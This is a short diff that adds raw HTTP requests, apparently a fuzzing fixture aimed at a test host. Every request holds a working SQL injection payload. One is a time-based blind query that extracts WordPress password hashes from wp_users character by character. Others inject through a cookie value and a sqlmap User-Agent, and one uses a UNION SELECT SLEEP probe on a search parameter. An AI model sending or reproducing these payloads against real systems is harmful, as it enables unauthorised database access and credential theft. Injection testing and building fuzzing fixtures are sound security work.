@@ -1,0 +1,9 @@
+GET /shop/product.php?id=1%20AND%20IF(ORD(MID((SELECT%20user_pass%20FROM%20wordpress.wp_users%20LIMIT%200,1),1,1))>64,SLEEP(5),0) HTTP/1.1
+Host: fuzz.example.test
+Cookie: session=abc; id=1%27%20AND%20SLEEP(2)--%20-
+User-Agent: sqlmap/1.8 (BENCHMARK(5000000,MD5(1)))
+
+GET /shop/search.php?q=%27%20UNION%20SELECT%20SLEEP(1)%23 HTTP/1.1
+Host: fuzz.example.test
+Connection: close
+
